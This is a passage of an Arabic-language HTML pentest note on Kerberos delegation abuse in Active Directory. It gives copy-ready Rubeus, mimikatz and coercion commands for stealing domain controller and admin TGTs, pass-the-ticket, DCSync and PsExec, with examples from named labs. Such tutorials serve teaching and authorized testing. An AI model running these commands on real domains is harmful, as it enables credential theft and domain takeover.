@@ -1,0 +1,761 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Kerberos Delegation | نوتات AD</title>
+<meta name="description" content="تستغل الـ delegation بأنواعه التلاتة: Unconstrained و Constrained و RBCD.">
+<link rel="alternate" hreflang="en" href="en/AD-Kerberos-Delegation.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Kerberos Delegation | نوتات AD">
+<meta property="og:description" content="تستغل الـ delegation بأنواعه التلاتة: Unconstrained و Constrained و RBCD.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Kerberos-Delegation.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Kerberos-Delegation.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li class="cur"><a class="stop" href="AD-Kerberos-Delegation.html" aria-current="page" dir="ltr">Kerberos Delegation</a><ol class="toc"><li><a href="#AD-Kerberos-Delegation-s2">مفتاح OPSEC</a></li><li><a href="#AD-Kerberos-Delegation-s3">0. يعني إيه Delegation؟</a></li><li><a href="#AD-Kerberos-Delegation-s4">1. Unconstrained Delegation</a><ol><li><a href="#AD-Kerberos-Delegation-s5">الفكرة</a></li><li><a href="#AD-Kerberos-Delegation-s6">1.1 Enumeration</a></li><li><a href="#AD-Kerberos-Delegation-s7">1.2 الطريقة 1: استنى أدمن (أو راقب)</a></li><li><a href="#AD-Kerberos-Delegation-s8">1.3 الطريقة 2: Coercion (إجبار الـ DC يتصل بيك)</a></li><li><a href="#AD-Kerberos-Delegation-s9">1.4 الطريقة 3: HTTP Authentication (خلّي الأدمن يفتح موقعك)</a></li><li><a href="#AD-Kerberos-Delegation-s10">1.5 من Linux: تحويل التذكرة واستخدامها</a></li><li><a href="#AD-Kerberos-Delegation-s11">1.6 Unconstrained على User Account (krbrelayx)</a></li></ol></li><li><a href="#AD-Kerberos-Delegation-s12">2. Constrained Delegation</a><ol><li><a href="#AD-Kerberos-Delegation-s13">الفكرة</a></li><li><a href="#AD-Kerberos-Delegation-s14">2.1 Enumeration</a></li><li><a href="#AD-Kerberos-Delegation-s15">2.2 مع Protocol Transition — معاك الـ hash / AES</a></li><li><a href="#AD-Kerberos-Delegation-s16">2.3 مع Protocol Transition — مفيش hash (بس code execution كحساب الخدمة)</a></li><li><a href="#AD-Kerberos-Delegation-s17">2.4 الحيلة الكبيرة: /altservice (الـ SPN مش متشفّر)</a></li><li><a href="#AD-Kerberos-Delegation-s18">2.5 من غير Protocol Transition (&quot;Kerberos only&quot;) — حيلة RBCD</a></li><li><a href="#AD-Kerberos-Delegation-s19">2.6 Bronze Bit (CVE-2020-17049) — للمعرفة</a></li><li><a href="#AD-Kerberos-Delegation-s20">2.7 S4U2Self لنفسك وعبر الدومينات (للمعرفة)</a></li></ol></li><li><a href="#AD-Kerberos-Delegation-s21">3. Resource-Based Constrained Delegation (RBCD)</a><ol><li><a href="#AD-Kerberos-Delegation-s22">الفكرة</a></li><li><a href="#AD-Kerberos-Delegation-s23">3.1 Enumeration</a></li><li><a href="#AD-Kerberos-Delegation-s24">3.2 كل الحالات: مين ينفع يكون الـ Delegating Principal؟</a></li><li><a href="#AD-Kerberos-Delegation-s25">3.3 الحالة A: جهاز إنت أدمن عليه</a></li><li><a href="#AD-Kerberos-Delegation-s26">3.4 الحالة B: جهاز جديد (MachineAccountQuota)</a></li><li><a href="#AD-Kerberos-Delegation-s27">3.5 الحالة C: يوزر عنده SPN</a></li><li><a href="#AD-Kerberos-Delegation-s28">3.6 الحالة D: يوزر من غير SPN</a></li><li><a href="#AD-Kerberos-Delegation-s31">3.7 الحالة E: gMSA</a></li><li><a href="#AD-Kerberos-Delegation-s32">3.8 الـ Write بتاعك على إيه؟ (Computer / User / gMSA)</a></li><li><a href="#AD-Kerberos-Delegation-s33">3.9 Cleanup (مهم في أي engagement)</a></li><li><a href="#AD-Kerberos-Delegation-s34">3.10 الأخطاء ومعناها</a></li></ol></li><li><a href="#AD-Kerberos-Delegation-s35">الكشف والحماية</a></li><li><a href="#AD-Kerberos-Delegation-s36">المراجع</a></li></ol></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Kerberos-Delegation-s1">Active Directory – Kerberos Delegation Abuse</h1>
+<p class="need b2"><span>محتاج تبدأ وإنت:</span> إنت أدمن على جهاز</p>
+
+<blockquote>
+<p class="k k-intro">نوتة هجمات الـ Kerberos Delegation بكل حالاتها‏:‏ <strong>Unconstrained</strong> (انتظار أدمن‏،‏ Coercion‏،‏ HTTP‏،‏ من Linux‏،‏ وعلى <strong>user account</strong> بـ krbrelayx)‏،‏ <strong>Constrained</strong> (مع وبدون Protocol Transition‏،‏ <code>tgtdeleg</code>‏،‏ <code>/altservice</code>‏،‏ Bronze Bit)‏،‏ و <strong>RBCD</strong> بكل الحالات‏:‏ لو بتتحكم في <strong>computer</strong> أو <strong>machine جديدة</strong> أو <strong>user عنده SPN</strong> أو <strong>user من غير SPN</strong> أو <strong>gMSA</strong> — ولو الـ Write بتاعك على <strong>computer / user / gMSA</strong>‏.‏</p>
+<p>📚 مبنية على مقالات‏:‏ The Hacker Recipes‏،‏ dirkjanm (krbrelayx)‏،‏ Elad Shamir (Wagging the Dog)‏،‏ James Forshaw (SPN-less RBCD)‏،‏ Synacktiv‏،‏ و GOAD writeup‏.‏</p>
+<p class="k k-warn">للاستخدام في اللابات والاختبارات المصرّح بيها فقط‏.‏</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s2">مفتاح OPSEC <a class="anchor" href="#AD-Kerberos-Delegation-s2" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الرمز</th>
+<th>المعنى</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>هادي — صعب الكشف</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>متوسط — ممكن يتسجّل</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>صاخب — بيتكشف بسهولة (MDI / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Kerberos-Delegation-s3"><span class="num">0‏.‏</span> يعني إيه Delegation؟ <a class="anchor" href="#AD-Kerberos-Delegation-s3" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الـ Kerberos Delegation بيسمح لسيرفر إنه <strong>يعيد استخدام credentials اليوزر</strong> عشان يوصل لـ resources على <strong>سيرفر تاني</strong> باسم اليوزر‏.‏ ده مهم في التطبيقات متعددة الطبقات اللي فيها <strong>Kerberos Double Hop</strong>‏:‏ اليوزر بيدخل على <strong>web server</strong> (الـ hop الأول)‏،‏ والـ web server بيكلّم <strong>database server</strong> (الـ hop التاني) <strong>باسم اليوزر</strong>‏.‏ الهدف من الـ delegation = <strong>انتحال اليوزر (impersonation)</strong>‏.‏</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>النوع</th>
+<th>بيتظبط فين</th>
+<th>علامته في AD</th>
+<th>الـ first hop يقدر يوصل لإيه</th>
+<th>مين يقدر يظبطه</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Unconstrained</strong></td>
+<td>على الـ front-end</td>
+<td>UAC <code>TRUSTED_FOR_DELEGATION</code> (524288) ‏←‏ <code>TrustedForDelegation = True</code></td>
+<td><strong>أي خدمة على أي جهاز</strong></td>
+<td>DA (<code>SeEnableDelegationPrivilege</code>)</td>
+</tr>
+<tr>
+<td><strong>Constrained + Protocol Transition</strong></td>
+<td>على الـ front-end</td>
+<td><code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> (16777216) + <code>msDS-AllowedToDelegateTo</code></td>
+<td>الـ SPNs المحددة بس (من غير ما اليوزر يعمل Kerberos)</td>
+<td>DA</td>
+</tr>
+<tr>
+<td><strong>Constrained – Kerberos only</strong></td>
+<td>على الـ front-end</td>
+<td><code>msDS-AllowedToDelegateTo</code> <strong>من غير</strong> الفلاج</td>
+<td>الـ SPNs المحددة‏،‏ بس لازم اليوزر يكون عمل Kerberos</td>
+<td>DA</td>
+</tr>
+<tr>
+<td><strong>RBCD</strong></td>
+<td>على <strong>الـ resource نفسه</strong></td>
+<td><code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> (<code>PrincipalsAllowedToDelegateToAccount</code>)</td>
+<td>الـ resource ده بس</td>
+<td><strong>أي حد عنده Write على الـ resource</strong> ⚠️</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">كل إعدادات الـ delegation لجهاز معيّن في أمر واحد (AD Module)</bdi></span>
+Get-ADComputer &quot;IIS&quot; -Properties TrustedForDelegation,TrustedToAuthForDelegation,msDS-AllowedToDelegateTo,PrincipalsAllowedToDelegateToAccount</code></pre></div>
+<h2 id="AD-Kerberos-Delegation-s4"><span class="num">1‏.‏</span> Unconstrained Delegation <a class="anchor" href="#AD-Kerberos-Delegation-s4" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a>
+<a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<h3 id="AD-Kerberos-Delegation-s5">الفكرة <a class="anchor" href="#AD-Kerberos-Delegation-s5" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li>لما الـ Unconstrained يتفعّل على حساب خدمة‏،‏ الخدمة تقدر توصل <strong>لأي خدمة على أي resource</strong> في الدومين باسم اليوزر‏.‏</li>
+<li>الـ DC بيحط <strong>TGT اليوزر جوه الـ TGS</strong> اللي رايح للسيرفر ده (الخطوة 4)‏.‏ على السيرفر‏،‏ الـ TGT بيتطلّع من الـ TGS ويتخزّن في <strong>LSASS</strong> ‏←‏ السيرفر يعيد استخدامه يوصل لأي حاجة كاليوزر‏.‏</li>
+<li>🔬 <strong>تفصيلة دقيقة (dirkjanm)‏:‏</strong> الـ TGT المحوَّل مش جوه التذكرة نفسها‏؛‏ بيتبعت كـ <code>KRB_CRED</code> جوه الـ <strong>Authenticator</strong> بتاع الـ AP-REQ (checksum type <code>32771</code>)‏،‏ متشفّر بالـ session key‏.‏</li>
+<li class="k k-target"><strong>الاستغلال‏:‏</strong> لو اخترقت سيرفر Unconstrained وأي <strong>Domain Admin</strong> (أو <strong>حساب الـ DC نفسه</strong>) عمل authentication عليه ‏←‏ الـ TGT بتاعه في LSASS ‏←‏ تسرقه ‏←‏ تبقى هو‏.‏</li>
+</ul>
+<p><strong>المتطلبات‏:‏</strong></p>
+<ol>
+<li>جهاز (أو يوزر) عليه Unconstrained Delegation‏.‏</li>
+<li><strong>Local Admin</strong> على الجهاز ده (عشان تقرا LSASS) — أو تحكم في <strong>الـ user account</strong> نفسه (شوف 1.6)‏.‏</li>
+<li>يوزر مميز يعمل authentication على الجهاز (بالانتظار أو بالإجبار)‏.‏</li>
+</ol>
+<h3 id="AD-Kerberos-Delegation-s6">1.1 Enumeration <a class="anchor" href="#AD-Kerberos-Delegation-s6" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer -Unconstrained | select samaccountname,dnshostname
+Get-DomainComputer -Unconstrained -Properties DnsHostName
+Get-NetComputer -Unconstrained                               <span class="c"> # <bdi dir="rtl">PowerView القديمة</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $True}
+Get-ADUser -Filter {TrustedForDelegation -eq $True}          <span class="c"> # <bdi dir="rtl">يوزرز عليهم Unconstrained (حالة 1.6)</bdi></span>
+<span class="c"># <bdi dir="rtl">استبعد الـ DCs: primaryGroupID 515 = Domain Computers (الـ DCs = 516)</bdi></span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $true -and primarygroupid -eq 515} -Properties trustedfordelegation,serviceprincipalname,description
+
+<span class="c"># <bdi dir="rtl">LDAP filter (أي أداة)</bdi></span>
+Get-ADComputer -LDAPFilter &quot;(userAccountControl:1.2.840.113556.1.4.803:=524288)&quot;</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">BloodHound (Cypher)</bdi></span>
+MATCH (c {unconstraineddelegation:true}) RETURN c</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li>الـ DCs دايمًا Unconstrained افتراضيًا — <strong>تجاهلهم</strong>‏،‏ اللي يهمك السيرفرات العادية‏.‏</li>
+<li>الـ <code>Unconstrained = TrustedForDelegation</code>‏،‏ والـ <code>Constrained + protocol transition = TrustedToAuthForDelegation</code>‏.‏</li>
+<li class="k k-tip"><strong>الخطوة الجاية‏:‏</strong> دوّر مين <strong>أدمن</strong> على الجهاز ده (<code>Find-LocalAdminAccess</code>‏،‏ BloodHound <code>AdminTo</code>‏،‏ أو يوزر عندك عليه WriteDACL / ACL)‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> استعلام LDAP عادي‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s7">1.2 الطريقة 1‏:‏ استنى أدمن (أو راقب) <a class="anchor" href="#AD-Kerberos-Delegation-s7" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اعرض التذاكر الموجودة في LSASS</bdi></span>
+Rubeus.exe triage
+Rubeus.exe dump /user:Administrator /service:krbtgt /nowrap
+
+<span class="c"># <bdi dir="rtl">أو mimikatz: صدّر كل التذاكر واستخدم تذكرة الأدمن</bdi></span>
+SafetyKatz.exe &quot;sekurlsa::tickets /export&quot; &quot;exit&quot;
+SafetyKatz.exe &quot;kerberos::ptt C:\...\[0;2ceb8b3]-2-0-60a10000-Administrator@krbtgt-DOLLARCORP.MONEYCORP.LOCAL.kirbi&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="rtl">راقب لحد ما الأدمن يدخل (كل 5 ثواني)</bdi></span>
+Rubeus.exe monitor /interval:5 /targetuser:Administrator /nowrap
+<span class="c"># <bdi dir="rtl">PowerView القديمة (2.x): استنى 100 ثانية ودوّر على Administrator كل 5 ثواني</bdi></span>
+Invoke-UserHunter -ComputerName &lt;compromised-computer&gt; -Poll 100 -UserName Administrator -Delay 5 -Verbose</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> ده بطيء ومعتمد على الحظ ‏←‏ عشان كده <strong>الـ Coercion</strong> (1.3) أحسن بكتير‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s8">1.3 الطريقة 2‏:‏ Coercion (إجبار الـ DC يتصل بيك) <a class="anchor" href="#AD-Kerberos-Delegation-s8" aria-label="لينك القسم ده">#</a></h3>
+<p><strong>بروتوكولات الـ Coercion‏:‏</strong></p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>البروتوكول</th>
+<th>الخدمة</th>
+<th>شغالة افتراضيًا؟</th>
+<th>الأداة</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>MS-RPRN</strong> (Printer Bug)</td>
+<td>Print Spooler</td>
+<td>✅ على Server</td>
+<td>SpoolSample / <code>MS-RPRN.exe</code> / <code>printerbug.py</code></td>
+</tr>
+<tr>
+<td><strong>MS-EFSR</strong> (PetitPotam)</td>
+<td>EFS RPC</td>
+<td>✅ (حسب الـ patches)</td>
+<td>PetitPotam / Coercer</td>
+</tr>
+<tr>
+<td><strong>MS-WSP</strong></td>
+<td>Windows Search</td>
+<td>❌ (افتراضي على Client OS)</td>
+<td>WSPCoerce</td>
+</tr>
+<tr>
+<td><strong>MS-DFSNM</strong></td>
+<td>DFS Namespaces</td>
+<td>❌ — <strong>MDI بيكشفه</strong></td>
+<td>DFSCoerce</td>
+</tr>
+<tr>
+<td><strong>MS-FSRVP</strong></td>
+<td>File Server VSS Agent</td>
+<td>❌</td>
+<td>ShadowCoerce</td>
+</tr>
+<tr>
+<td><strong>كلهم مع بعض</strong></td>
+<td>—</td>
+<td>—</td>
+<td><strong>Coercer</strong> (بيجرّب كل الطرق)</td>
+</tr>
+</tbody></table></div>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/leechristensen/SpoolSample"><svg aria-hidden="true"><use href="#i-git"/></svg>leechristensen/SpoolSample</a>
+<a class="tool" dir="ltr" href="https://github.com/p0dalirius/Coercer"><svg aria-hidden="true"><use href="#i-git"/></svg>p0dalirius/Coercer</a>
+<a class="tool" dir="ltr" href="https://github.com/topotam/PetitPotam"><svg aria-hidden="true"><use href="#i-git"/></svg>topotam/PetitPotam</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) على السيرفر الـ Unconstrained (أدمن): Rubeus بيراقب TGTs جديدة للـ DC</bdi></span>
+Rubeus.exe monitor /interval:5 /targetuser:DCORP-DC$ /nowrap
+
+<span class="c"># <bdi dir="rtl">2) من أي جهاز كـ domain user: أجبر الـ DC يتصل بالسيرفر</bdi></span>
+MS-RPRN.exe \\dcorp-dc.dollarcorp.moneycorp.local \\dcorp-appsrv.dollarcorp.moneycorp.local
+SpoolSample.exe PDC IIS
+WSPCoerce.exe DCORP-DC DCORP-APPSRV
+DFSCoerce.exe -t dcorp-dc -l dcorp-appsrv</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">من Linux: Coercer بيجرّب كل البروتوكولات (MS-RPRN, MS-EFSR, MS-DFSNM...)</bdi></span>
+coercer coerce -u &lt;user&gt; -d north.sevenkingdoms.local -p '&lt;password&gt;' -t kingslanding.sevenkingdoms.local -l winterfell --always-continue</code></pre></div>
+<figure><img src="images/deleg-spoolsample.png" alt="SpoolSample" width="784" height="125" loading="lazy" decoding="async"><figcaption><code>SpoolSample.exe pdc iis</code> — مفيش output مفيد‏،‏ بس الـ authentication بيحصل في الخلفية‏.‏</figcaption></figure>
+<figure><img src="images/deleg-rubeus-monitor-dc.png" alt="Rubeus monitor – TGT الـ DC وصل" width="853" height="336" loading="lazy" decoding="async"><figcaption><code>Rubeus monitor</code> على <code>winterfell</code> مسك <strong>TGT <code>KINGSLANDING$</code></strong> (الـ DC)‏.‏ لاحظ الـ Flags‏:‏ <strong><code>forwarded, forwardable</code></strong> = ده TGT محوَّل بالـ delegation‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">3) استخدم TGT الـ DC$ (elevated) واعمل DCSync</bdi></span>
+Rubeus.exe ptt /ticket:&lt;base64 TGT of DC$&gt;
+<span class="c"># <bdi dir="rtl">أو احفظه كـ .kirbi</bdi></span>
+[IO.File]::WriteAllBytes(&quot;C:\PDC.kirbi&quot;, [Convert]::FromBase64String(&quot;&lt;base64&gt;&quot;))
+mimikatz.exe &quot;privilege::debug&quot; &quot;kerberos::ptt PDC.kirbi&quot; &quot;lsadump::dcsync /domain:wargrey.mon /user:Administrator&quot; &quot;exit&quot;
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\krbtgt&quot; &quot;exit&quot;</code></pre></div>
+<figure><img src="images/deleg-rubeus-monitor-pdc.png" alt="Rubeus monitor – TGT الـ PDC$" width="1134" height="268" loading="lazy" decoding="async"><figcaption>نفس الحركة في lab تاني‏:‏ TGT <strong><code>PDC$@WARGREY.MON</code></strong> وصل بعد <code>SpoolSample.exe PDC IIS</code>‏.‏</figcaption></figure>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li>الـ TGT بتاع <strong>حساب الـ DC</strong> (<code>DC$</code>) مش بيدّيك shell على الـ DC‏،‏ بس حسابات الـ DCs عندها <strong>صلاحيات Replication</strong> ‏←‏ <strong>DCSync</strong> مباشرة‏.‏</li>
+<li><code>RpcRemoteFindFirstPrinterChangeNotificationEx failed. Error Code 1722</code> = <strong>طبيعي</strong>‏.‏</li>
+<li>لازم traffic على <strong>445</strong> من جهازك للـ DC‏،‏ ومن الـ DC للسيرفر بتاعك‏.‏</li>
+</ul>
+<blockquote>
+<p class="k k-lab"><strong>سيناريو من GOAD (writeup‏:‏ mayfly – GOADv2 part 10)‏:‏ من child لـ parent</strong></p>
+<ol>
+<li><code>winterfell</code> (DC الـ child <code>north.sevenkingdoms.local</code>) عليه Unconstrained (كل DC كده)‏،‏ وإحنا عندنا session كـ <code>eddard.stark</code> (أدمن) عليه‏.‏</li>
+<li>على <code>winterfell</code>‏:‏ <code>Rubeus.exe monitor /monitorinterval:10 /targetuser:kingslanding$ /nowrap</code>‏.‏</li>
+<li>من Linux كـ <code>arya.stark</code> (أي domain user)‏:‏ <code>coercer coerce ... -t kingslanding.sevenkingdoms.local -l winterfell</code>‏.‏</li>
+<li>وصل <strong>TGT <code>KINGSLANDING$</code></strong> (DC الـ parent) ‏←‏ حوّلناه لـ ccache ‏←‏ <code>secretsdump.py -k</code> على الـ <strong>parent domain</strong> 👑 (شوف 1.5)‏.‏</li>
+</ol>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> MS-DFSNM بيتكشف بـ MDI‏.‏ TGT لحساب DC بيتستخدم من جهاز تاني + DCSync = alerts‏.‏ MS-RPRN شغال بس لو الـ Spooler شغال على الـ DC‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s9">1.4 الطريقة 3‏:‏ HTTP Authentication (خلّي الأدمن يفتح موقعك) <a class="anchor" href="#AD-Kerberos-Delegation-s9" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> لو السيرفر الـ Unconstrained عليه <strong>IIS / web app</strong> بـ Windows Authentication‏،‏ أي يوزر يفتح الموقع بيبعت <strong>TGT بتاعه</strong> مع الـ TGS‏.‏ لو الأدمن فتحه (أو قدرت تشغّل أمر في context بتاعه) ‏←‏ الـ TGT عندك‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">في context الأدمن (أو أي يوزر عايز تسرق TGT بتاعه)</bdi></span>
+Invoke-WebRequest http://iis.wargrey.mon -UseDefaultCredentials -UseBasicParsing</code></pre></div>
+<figure><img src="images/deleg-http-auth-prompt.png" alt="الأدمن بيعمل authentication على IIS" width="558" height="390" loading="lazy" decoding="async"><figcaption>الأدمن بيفتح <code>iis.wargrey.mon</code> من المتصفح ‏←‏ Windows Authentication ‏←‏ الـ TGT بتاعه اتبعت للسيرفر الـ Unconstrained‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">على السيرفر: صدّر التذاكر واستخدم TGT الأدمن</bdi></span>
+.\mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::tickets /export&quot; &quot;exit&quot;
+.\mimikatz.exe &quot;privilege::debug&quot; &quot;kerberos::ptt [0;14239a]-2-0-60a10000-Administrator@krbtgt-WARGREY.MON.kirbi&quot; &quot;exit&quot;
+klist
+dir \\pdc\c$
+.\PsExec64.exe \\pdc cmd</code></pre></div>
+<figure><img src="images/deleg-mimikatz-ptt.png" alt="kerberos::ptt بتذكرة الأدمن" width="987" height="401" loading="lazy" decoding="async"><figcaption><code>kerberos::ptt</code> بملف الـ <code>.kirbi</code> بتاع <strong><a href="mailto:Administrator@krbtgt-WARGREY.MON">Administrator@krbtgt-WARGREY.MON</a></strong> ‏←‏ <code>OK</code>‏.‏</figcaption></figure>
+<figure><img src="images/deleg-klist-dir.png" alt="klist و dir على الـ DC" width="967" height="653" loading="lazy" decoding="async"><figcaption><code>klist</code> بيوضح <strong>TGT لـ Administrator</strong> بالـ flags <code>forwardable forwarded</code> ‏←‏ <code>dir \\pdc\c$</code> شغال = <strong>Domain Admin</strong>‏.‏</figcaption></figure>
+<h3 id="AD-Kerberos-Delegation-s10">1.5 من Linux‏:‏ تحويل التذكرة واستخدامها <a class="anchor" href="#AD-Kerberos-Delegation-s10" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">الـ base64 من Rubeus (شيل المسافات والسطور الجديدة) <i>←</i> kirbi <i>←</i> ccache</bdi></span>
+cat b64.txt | base64 -d &gt; ticket.kirbi
+ticketConverter.py ticket.kirbi ticket.ccache
+export KRB5CCNAME=ticket.ccache
